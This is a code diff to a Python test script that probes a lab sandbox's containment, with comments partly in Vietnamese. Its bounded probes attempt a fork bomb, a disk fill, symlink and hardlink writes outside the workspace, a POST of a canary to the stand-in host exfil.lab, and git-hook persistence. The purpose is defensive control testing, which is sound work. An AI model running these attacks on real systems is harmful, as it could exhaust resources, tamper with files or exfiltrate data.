@@ -4,8 +4,12 @@ Mỗi probe trả về "blocked" (control đã chặn) hoặc "LEAKED" (lọt). 
 Probe được thiết kế có giới hạn: không làm treo máy nếu lỡ chạy ngoài sandbox.
 """
 import errno
+import json
 import os
 import subprocess
+import sys
+import tempfile
+import urllib.error
 import urllib.request
 
 # File mồi do lab/setup.sh tạo sẵn, nằm NGOÀI workspace. Không bao giờ trỏ vào file hệ thống thật.
@@ -14,15 +18,29 @@ WORKSPACE = os.environ.get("D24_WORKSPACE", os.path.abspath("workspace"))
 EXFIL_URL = os.environ.get("D24_EXFIL_URL", "http://exfil.lab:8099/collect")
 
 
+def record(probe: str, result: str, **details) -> str:
+    """Diagnostics go to stderr; stdout stays compatible with asr.py."""
+    print(json.dumps({"probe": probe, "result": result, **details}, ensure_ascii=False),
+          file=sys.stderr, flush=True)
+    return result
+
+
+def failure(probe: str, exc: OSError, expected: tuple[int, ...], **details) -> str:
+    result = "blocked" if exc.errno in expected else f"error: {exc}"
+    return record(probe, result, errno=exc.errno,
+                  errno_name=errno.errorcode.get(exc.errno, "UNKNOWN"),
+                  exception=type(exc).__name__, message=str(exc), **details)
+
+
 def fork_probe(n: int = 500) -> str:
     """Kỳ vọng: giới hạn PIDs (vd. --pids-limit=128) chặn trước khi tạo đủ n process."""
     procs = []
     try:
         for _ in range(n):
             procs.append(subprocess.Popen(["sleep", "5"]))
-        return "LEAKED"                                  # tạo đủ n process → không có giới hạn
-    except OSError:                                      # EAGAIN: Resource temporarily unavailable
-        return "blocked"
+        return record("fork_bomb", "LEAKED", created=len(procs), limit=n)
+    except OSError as exc:
+        return failure("fork_bomb", exc, (errno.EAGAIN,), created=len(procs), limit=n)
     finally:
         for p in procs:
             p.kill()
@@ -32,11 +50,9 @@ def fork_probe(n: int = 500) -> str:
 def _writable_path(candidates: list[str]) -> str | None:
     """Thư mục đầu tiên thật sự ghi được. Không ghi được một chỗ thì kẻ tấn công ghi chỗ khác."""
     for d in candidates:
-        probe = os.path.join(d, ".d24_write_test")
         try:
-            with open(probe, "wb") as f:
+            with tempfile.NamedTemporaryFile(prefix=".d24_write_test_", dir=d) as f:
                 f.write(b"x")
-            os.remove(probe)
             return os.path.join(d, "d24_fill.bin")
         except OSError:
             continue
@@ -57,32 +73,44 @@ def disk_probe(mb: int = 256, path: str | None = None) -> str:
     path = path or os.environ.get("D24_FILL_PATH") or _writable_path(["/tmp", WORKSPACE])
     if path is None:
         return "error: không tìm được chỗ nào ghi được để thử giới hạn dung lượng"
-    existed = os.path.exists(path)                       # chỉ dọn file do chính probe tạo ra
+    existed = os.path.lexists(path)
+    if existed:
+        return record("disk_fill", "error: fixture already exists", path=path)
+    created = False
     try:
-        with open(path, "wb") as f:
+        with open(path, "xb") as f:
+            created = True
             for _ in range(mb):
                 f.write(os.urandom(1 << 20))
                 f.flush()
-        return "LEAKED"
+        return record("disk_fill", "LEAKED", path=path, bytes_written=mb << 20)
     except OSError as e:
         if e.errno in (errno.ENOSPC, errno.EDQUOT, errno.EFBIG):   # hết chỗ, hết quota, vượt ulimit -f
-            return "blocked"
-        return f"error: {e}"
+            return failure("disk_fill", e, (errno.ENOSPC, errno.EDQUOT, errno.EFBIG), path=path)
+        return failure("disk_fill", e, (), path=path)
     finally:
-        if not existed and os.path.isfile(path):
+        if created and os.path.isfile(path):
             os.remove(path)
 
 
 def _write_through(make_link, link: str) -> str:
+    name = "hard_link" if make_link is os.link else "symlink_traversal"
+    created = False
+    stage = "create_link"
     try:
+        if not os.path.isfile(OUTSIDE):
+            return record(name, "error: missing outside fixture", outside=OUTSIDE)
         make_link(OUTSIDE, link)
+        created = True
+        stage = "write_target"
         with open(link, "a") as f:
             f.write("x")                                 # ghi xuyên link → chạm file ngoài workspace
-        return "LEAKED"
-    except OSError:
-        return "blocked"
+        return record(name, "LEAKED", outside=OUTSIDE, stage=stage)
+    except OSError as exc:
+        return failure(name, exc, (errno.EPERM, errno.EACCES, errno.EROFS), stage=stage,
+                       outside=OUTSIDE, link=link)
     finally:
-        if os.path.lexists(link):
+        if created and os.path.lexists(link):
             os.remove(link)
 
 
@@ -99,7 +127,37 @@ def hardlink_probe() -> str:
 def exfil_probe(canary: str) -> str:
     """Kỳ vọng: egress proxy từ chối (exfil.lab không có trong allowlist). srt đặt sẵn HTTP(S)_PROXY."""
     try:
-        urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
-        return "LEAKED"
-    except OSError:
-        return "blocked"
+        with urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3) as response:
+            return record("exfiltration", "LEAKED", http_status=response.status, url=EXFIL_URL)
+    except urllib.error.HTTPError as exc:
+        return record("exfiltration", "blocked" if exc.code == 403 else f"error: HTTP {exc.code}",
+                      http_status=exc.code, message=str(exc), url=EXFIL_URL)
+    except OSError as exc:
+        reason = getattr(exc, "reason", exc)
+        if isinstance(reason, OSError):
+            return failure("exfiltration", reason, (errno.ENETUNREACH, errno.EHOSTUNREACH), url=EXFIL_URL)
+        return record("exfiltration", f"error: {exc}", message=str(exc), url=EXFIL_URL)
+
+
+def git_hook_probe() -> str:
+    """Bounded persistence attempt: write an inert hook in an isolated fake repository.
+
+    The fixture must exist before execution. Never writes into the real repository's
+    .git directory, never runs a hook, and never overwrites an existing file.
+    Only filesystem permission failures count as a block, not ENOENT/EXDEV.
+    """
+    hook_dir = os.path.join(WORKSPACE, "hook-fixture", ".git", "hooks")
+    hook = os.path.join(hook_dir, "post-commit")
+    created = False
+    if not os.path.isdir(hook_dir):
+        return record("git_hook_persistence", "error: missing hook fixture", path=hook_dir)
+    try:
+        with open(hook, "x", encoding="utf-8") as output:
+            created = True
+            output.write("#!/bin/sh\n# inert lab fixture; never executed\nexit 0\n")
+        return record("git_hook_persistence", "LEAKED", path=hook)
+    except OSError as exc:
+        return failure("git_hook_persistence", exc, (errno.EPERM, errno.EACCES, errno.EROFS), path=hook)
+    finally:
+        if created:
+            os.unlink(hook)
